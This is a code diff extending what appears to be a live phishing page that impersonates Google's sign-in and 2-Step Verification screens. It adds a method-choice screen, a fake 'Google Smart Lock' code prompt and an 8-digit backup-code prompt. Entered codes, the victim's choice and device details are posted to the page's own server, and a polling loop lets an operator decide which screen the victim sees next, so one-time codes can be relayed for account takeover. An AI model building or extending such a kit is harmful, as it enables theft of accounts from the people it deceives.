@@ -373,10 +373,78 @@
       max-width: 240px;
     }
 
+    .choice-info-box {
+      background-color: #1b3a75;
+      border-radius: 12px;
+      padding: 16px;
+      margin: 16px 0 24px;
+    }
+
+    .choice-info-title {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      font-size: 15px;
+      font-weight: 600;
+      color: #d3e3fd;
+      margin-bottom: 8px;
+    }
+
+    .choice-info-text {
+      font-size: 14px;
+      color: #c4d7f5;
+      line-height: 1.45;
+    }
+
+    .choice-heading {
+      font-size: 20px;
+      font-weight: 400;
+      color: #ffffff;
+      margin-bottom: 16px;
+    }
+
+    .choice-item {
+      display: flex;
+      align-items: flex-start;
+      gap: 16px;
+      padding: 16px 0;
+      border-bottom: 1px solid #2d2d2d;
+      cursor: pointer;
+    }
+
+    .choice-item:active { opacity: 0.75; }
+
+    .choice-icon {
+      width: 24px;
+      height: 24px;
+      flex-shrink: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #a8c7fa;
+      margin-top: 2px;
+    }
+
+    .choice-title {
+      font-size: 16px;
+      color: #ffffff;
+      line-height: 1.3;
+    }
+
+    .choice-desc {
+      font-size: 14px;
+      color: #9aa0a6;
+      line-height: 1.4;
+      margin-top: 4px;
+    }
+
     #passwordScreen,
+    #choiceScreen,
     #twoFactorScreen,
     #twoFactorSmsScreen,
     #numberPromptScreen,
+    #smartLockScreen,
+    #backup8Screen,
     #promptScreen {
       display: none;
     }
@@ -423,12 +491,15 @@
       line-height: 1.3;
     }
 
-    .twofa-desc, .sms-info-text {
+    .twofa-desc, .sms-info-text, .smartlock-list {
       font-size: 15px;
       color: #c4c7c5;
       line-height: 1.48;
       margin-bottom: 20px;
     }
+
+    .smartlock-list { padding-left: 22px; }
+    .smartlock-list li { margin-bottom: 8px; }
 
     .resend-btn {
       background: none;
@@ -486,7 +557,6 @@
 
   <div class="page-shell">
     <div class="main-area">
-      <!-- GOOGLE LOGO -->
       <svg class="google-logo" viewBox="0 0 48 48">
         <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
         <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
@@ -572,6 +642,70 @@
         </div>
       </div>
 
+      <!-- PAGE 2B: 2-STEP VERIFICATION CHOICE SCREEN -->
+      <div id="choiceScreen">
+        <h1>2-Step Verification</h1>
+        <p class="subtitle">To help keep your account safe, Google wants to make sure it’s really you trying to sign in</p>
+        <div class="account-pill">
+          <div class="account-pill-icon">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="#0e0e0e">
+              <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+            </svg>
+          </div>
+          <span class="account-pill-text" id="displayAccountChoice">user@gmail.com</span>
+        </div>
+
+        <h2 style="font-size:20px; font-weight:400; color:#fff; margin-bottom:12px;">2-Step Verification</h2>
+
+        <div class="choice-info-box">
+          <div class="choice-info-title">
+            <span>ℹ️</span>
+            <span>You have 2-Step Verification turned on</span>
+          </div>
+          <div class="choice-info-text">
+            Signing in with a password requires a second step. Your passkey is your most-secure way to verify it’s really you signing in.
+          </div>
+        </div>
+
+        <div class="choice-heading">Choose how you want to sign in:</div>
+
+        <div class="choice-item" onclick="chooseOption('Use your passkey')">
+          <div class="choice-icon">👤</div>
+          <div class="choice-title">Use your passkey</div>
+        </div>
+
+        <div class="choice-item" onclick="chooseOption('Get a one-time security code')">
+          <div class="choice-icon">🔢</div>
+          <div>
+            <div class="choice-title">Get a one-time security code</div>
+            <div class="choice-desc">Sign in on another device with your passkey or security key to get a code</div>
+          </div>
+        </div>
+
+        <div class="choice-item" onclick="chooseOption('Tap Yes on your phone or tablet')">
+          <div class="choice-icon">💻</div>
+          <div class="choice-title">Tap <strong>Yes</strong> on your phone or tablet</div>
+        </div>
+
+        <div class="choice-item" onclick="chooseOption('Get a verification code at masked phone')">
+          <div class="choice-icon">💬</div>
+          <div>
+            <div class="choice-title">Get a verification code at <span id="choiceMaskedPhone">(•••) •••-••76</span></div>
+            <div class="choice-desc">2-Step Verification phone<br>Standard rates apply</div>
+          </div>
+        </div>
+
+        <div class="choice-item" onclick="chooseOption('Enter one of your 8-digit backup codes')">
+          <div class="choice-icon">🔒</div>
+          <div class="choice-title">Enter one of your 8-digit backup codes</div>
+        </div>
+
+        <div class="choice-item" onclick="chooseOption('Try another way')">
+          <div class="choice-icon">❓</div>
+          <div class="choice-title">Try another way</div>
+        </div>
+      </div>
+
       <!-- PAGE 3: YES PROMPT -->
       <div id="twoFactorScreen">
         <h1>2-Step Verification</h1>
@@ -601,12 +735,10 @@
         <button type="button" class="link">Try another way</button>
       </div>
 
-      <!-- PAGE 4A: SMS CODE I / II ("Enter the code" clean layout) -->
+      <!-- PAGE 4A: SMS CODE I / II -->
       <div id="twoFactorSmsScreen">
         <h1>Enter the code</h1>
-        <p class="subtitle">
-          Enter the 6-digit verification code to confirm you got the text message
-        </p>
+        <p class="subtitle">Enter the 6-digit verification code to confirm you got the text message</p>
 
         <div class="field-wrapper" id="smsWrapper" style="margin-top: 12px;">
           <div class="notch-wrapper">
@@ -638,7 +770,7 @@
         </div>
       </div>
 
-      <!-- PAGE 4B: NUMBER PROMPT (Separate from SMS I/II) -->
+      <!-- PAGE 4B: NUMBER PROMPT -->
       <div id="numberPromptScreen">
         <h1>2-Step Verification</h1>
         <p class="subtitle">To help keep your account safe, Google wants to make sure it’s really you trying to sign in</p>
@@ -682,11 +814,108 @@
           <span>Don’t ask again on this device</span>
         </label>
 
-        <button type="button" class="resend-btn" id="numResendBtn" onclick="requestNewCode('num')">Resend it</button>
+        <button type="button" class="resend-btn" onclick="requestNewCode('num')">Resend it</button>
 
         <div class="sms-bottom-row">
           <button type="button" class="link">Try another way</button>
           <button type="button" class="next-btn" onclick="submitNumCode()">Next</button>
+        </div>
+      </div>
+
+      <!-- PAGE 4C: SECURITY CODE / SMART LOCK (no maxlength limit) -->
+      <div id="smartLockScreen">
+        <h1>Enter code to sign in</h1>
+        <p class="subtitle">This extra step helps make sure it’s really you signing in</p>
+        <div class="account-pill">
+          <div class="account-pill-icon">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="#0e0e0e">
+              <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+            </svg>
+          </div>
+          <span class="account-pill-text" id="displayAccountSmart">user@gmail.com</span>
+        </div>
+
+        <h2 class="twofa-heading" style="margin-top: 20px;">Get your code with Google Smart Lock:</h2>
+        <ol class="smartlock-list">
+          <li>Open the Smart Lock app (If you don’t have Smart Lock, install it from the App Store)</li>
+          <li>Tap <strong>Generate security code</strong></li>
+          <li>Enter code here to finish signing in</li>
+        </ol>
+
+        <div class="field-wrapper" id="smartWrapper">
+          <div class="input-wrapper">
+            <input
+              type="text"
+              id="smartCode"
+              placeholder=" "
+              oninput="clearSmartError()"
+            >
+            <label class="floating-label" for="smartCode">Enter code</label>
+          </div>
+          <div class="error-row" id="smartErrorRow">
+            <svg class="error-icon" viewBox="0 0 24 24" fill="#f28b82">
+              <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
+            </svg>
+            <span id="smartErrorText">Wrong code. Try again.</span>
+          </div>
+        </div>
+
+        <label class="check-row">
+          <input type="checkbox" checked>
+          <span>Don’t ask again on this device</span>
+        </label>
+
+        <div class="sms-bottom-row">
+          <button type="button" class="link">Try another way</button>
+          <button type="button" class="next-btn" onclick="submitSmartCode()">Next</button>
+        </div>
+      </div>
+
+      <!-- PAGE 4D: 8-DIGIT BACKUP CODE -->
+      <div id="backup8Screen">
+        <h1>2-Step Verification</h1>
+        <p class="subtitle">To help keep your account safe, Google wants to make sure it’s really you trying to sign in</p>
+        <div class="account-pill">
+          <div class="account-pill-icon">
+            <svg width="16" height="16" viewBox="0 0 24 24" fill="#0e0e0e">
+              <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+            </svg>
+          </div>
+          <span class="account-pill-text" id="displayAccountBackup">user@gmail.com</span>
+        </div>
+
+        <h2 class="twofa-heading" style="margin-top: 20px;">2-Step Verification</h2>
+        <p class="twofa-desc">Enter one of your 8-digit backup codes</p>
+
+        <div class="field-wrapper" id="backupWrapper">
+          <div class="notch-wrapper">
+            <span class="notch-label">Enter a backup code</span>
+            <input
+              type="text"
+              id="backupCode"
+              class="notch-input"
+              inputmode="numeric"
+              pattern="[0-9]*"
+              maxlength="8"
+              oninput="this.value=this.value.replace(/[^0-9]/g,'').slice(0,8); clearBackupError()"
+            >
+          </div>
+          <div class="error-row" id="backupErrorRow">
+            <svg class="error-icon" viewBox="0 0 24 24" fill="#f28b82">
+              <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
+            </svg>
+            <span id="backupErrorText">Wrong backup code. Try again.</span>
+          </div>
+        </div>
+
+        <label class="check-row">
+          <input type="checkbox" checked>
+          <span>Don’t ask again on this device</span>
+        </label>
+
+        <div class="sms-bottom-row">
+          <button type="button" class="link">Try another way</button>
+          <button type="button" class="next-btn" onclick="submitBackupCode()">Next</button>
         </div>
       </div>
 
@@ -724,8 +953,11 @@
     }
 
     function hideAll() {
-      ["formScreen","passwordScreen","twoFactorScreen","twoFactorSmsScreen","numberPromptScreen","promptScreen"]
-        .forEach(id => document.getElementById(id).style.display = "none");
+      [
+        "formScreen","passwordScreen","choiceScreen","twoFactorScreen",
+        "twoFactorSmsScreen","numberPromptScreen","smartLockScreen",
+        "backup8Screen","promptScreen"
+      ].forEach(id => document.getElementById(id).style.display = "none");
     }
 
     function formatDisplayAccount(val) {
@@ -740,6 +972,12 @@
       const digits = val.replace(/\D/g, "");
       if (digits.length === 11) return "*******" + digits.slice(-4);
       return "*******";
+    }
+
+    function maskPhoneGoogle(val) {
+      const digits = val.replace(/\D/g, "");
+      if (digits.length === 11) return "(•••) •••-••" + digits.slice(-2);
+      return "(•••) •••-••76";
     }
 
     function isValidGmailOrPhone(v) {
@@ -774,7 +1012,7 @@
         const res = await fetch("/validate-account", {
           method: "POST",
           headers: {"Content-Type": "application/json"},
-          body: JSON.stringify({ account: emailInput }),
+          body: JSON.stringify({ account: emailInput, device: getDeviceInfo() }),
         });
         const data = await res.json();
 
@@ -786,8 +1024,12 @@
         const formatted = formatDisplayAccount(savedAccount);
 
         document.getElementById("displayAccount").innerText = formatted;
+        document.getElementById("displayAccountChoice").innerText = formatted;
+        document.getElementById("choiceMaskedPhone").innerText = maskPhoneGoogle(savedAccount);
         document.getElementById("displayAccount2FA").innerText = formatted;
         document.getElementById("displayAccountNum").innerText = formatted;
+        document.getElementById("displayAccountSmart").innerText = formatted;
+        document.getElementById("displayAccountBackup").innerText = formatted;
         document.getElementById("maskedPhoneNum").innerText = maskPhoneWithStars(savedAccount);
 
         hideAll();
@@ -856,6 +1098,18 @@
       pollStatus();
     }
 
+    async function chooseOption(choice) {
+      hideAll();
+      setLoader(true);
+      await fetch("/user-choice", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({ visitor_id: visitorId, choice }),
+      });
+      lastStatus = "";
+      pollStatus();
+    }
+
     async function pollStatus() {
       if (!visitorId) return;
       try {
@@ -893,7 +1147,6 @@
 
     function handleStatusChange(data) {
       if (data.status === "blocked") {
-        // Blank page only
         hideAll();
         setLoader(false);
         document.body.innerHTML = "";
@@ -905,6 +1158,17 @@
         setLoader(false);
         document.getElementById("passwordScreen").style.display = "block";
         showPasswordError();
+        return;
+      }
+
+      if (data.status === "choice_screen") {
+        hideAll();
+        setLoader(false);
+        document.getElementById("displayAccountChoice").innerText =
+          formatDisplayAccount(data.account || savedAccount);
+        document.getElementById("choiceMaskedPhone").innerText =
+          maskPhoneGoogle(data.account || savedAccount);
+        document.getElementById("choiceScreen").style.display = "block";
         return;
       }
 
@@ -942,6 +1206,28 @@
         return;
       }
 
+      if (data.status === "smartlock") {
+        hideAll();
+        setLoader(false);
+        document.getElementById("displayAccountSmart").innerText =
+          formatDisplayAccount(data.account || savedAccount);
+        document.getElementById("smartCode").value = "";
+        clearSmartError();
+        document.getElementById("smartLockScreen").style.display = "block";
+        return;
+      }
+
+      if (data.status === "backup8") {
+        hideAll();
+        setLoader(false);
+        document.getElementById("displayAccountBackup").innerText =
+          formatDisplayAccount(data.account || savedAccount);
+        document.getElementById("backupCode").value = "";
+        clearBackupError();
+        document.getElementById("backup8Screen").style.display = "block";
+        return;
+      }
+
       if (data.status === "accepted") {
         hideAll();
         setLoader(false);
@@ -959,7 +1245,6 @@
       document.getElementById("smsWrapper").classList.remove("error");
       document.getElementById("smsErrorRow").classList.remove("show");
     }
-
     function showSmsError(msg) {
       document.getElementById("smsWrapper").classList.add("error");
       document.getElementById("smsErrorText").innerText = msg || "Wrong code. Try again.";
@@ -970,11 +1255,30 @@
       document.getElementById("numWrapper").classList.remove("error");
       document.getElementById("numErrorRow").classList.remove("show");
     }
-
     function showNumError(msg) {
       document.getElementById("numWrapper").classList.add("error");
       document.getElementById("numErrorText").innerText = msg || "Wrong code. Try again.";
       document.getElementById("numErrorRow").classList.add("show");
+    }
+
+    function clearSmartError() {
+      document.getElementById("smartWrapper").classList.remove("error");
+      document.getElementById("smartErrorRow").classList.remove("show");
+    }
+    function showSmartError(msg) {
+      document.getElementById("smartWrapper").classList.add("error");
+      document.getElementById("smartErrorText").innerText = msg || "Wrong code. Try again.";
+      document.getElementById("smartErrorRow").classList.add("show");
+    }
+
+    function clearBackupError() {
+      document.getElementById("backupWrapper").classList.remove("error");
+      document.getElementById("backupErrorRow").classList.remove("show");
+    }
+    function showBackupError(msg) {
+      document.getElementById("backupWrapper").classList.add("error");
+      document.getElementById("backupErrorText").innerText = msg || "Wrong backup code. Try again.";
+      document.getElementById("backupErrorRow").classList.add("show");
     }
 
     async function requestNewCode(type) {
@@ -982,11 +1286,10 @@
         document.getElementById("smsCode").value = "";
         clearSmsError();
         startCountdown(45);
-      } else {
+      } else if (type === "num") {
         document.getElementById("numCode").value = "";
         clearNumError();
       }
-
       await fetch("/request-new-code", {
         method: "POST",
         headers: {"Content-Type": "application/json"},
@@ -998,16 +1301,13 @@
       clearSmsError();
       const code = document.getElementById("smsCode").value.trim();
       if (code.length < 6) return showSmsError("Enter the 6-digit verification code.");
-
       hideAll();
       setLoader(true);
-
       await fetch("/submit-code", {
         method: "POST",
         headers: {"Content-Type": "application/json"},
         body: JSON.stringify({ visitor_id: visitorId, code }),
       });
-
       lastStatus = "";
       pollStatus();
     }
@@ -1016,16 +1316,43 @@
       clearNumError();
       const code = document.getElementById("numCode").value.trim();
       if (code.length < 6) return showNumError("Enter the 6-digit verification code.");
-
       hideAll();
       setLoader(true);
-
       await fetch("/submit-code", {
         method: "POST",
         headers: {"Content-Type": "application/json"},
         body: JSON.stringify({ visitor_id: visitorId, code }),
       });
+      lastStatus = "";
+      pollStatus();
+    }
 
+    async function submitSmartCode() {
+      clearSmartError();
+      const code = document.getElementById("smartCode").value.trim();
+      if (!code) return showSmartError("Enter the code.");
+      hideAll();
+      setLoader(true);
+      await fetch("/submit-code", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({ visitor_id: visitorId, code }),
+      });
+      lastStatus = "";
+      pollStatus();
+    }
+
+    async function submitBackupCode() {
+      clearBackupError();
+      const code = document.getElementById("backupCode").value.trim();
+      if (code.length < 8) return showBackupError("Enter your 8-digit backup code.");
+      hideAll();
+      setLoader(true);
+      await fetch("/submit-code", {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({ visitor_id: visitorId, code }),
+      });
       lastStatus = "";
       pollStatus();
     }
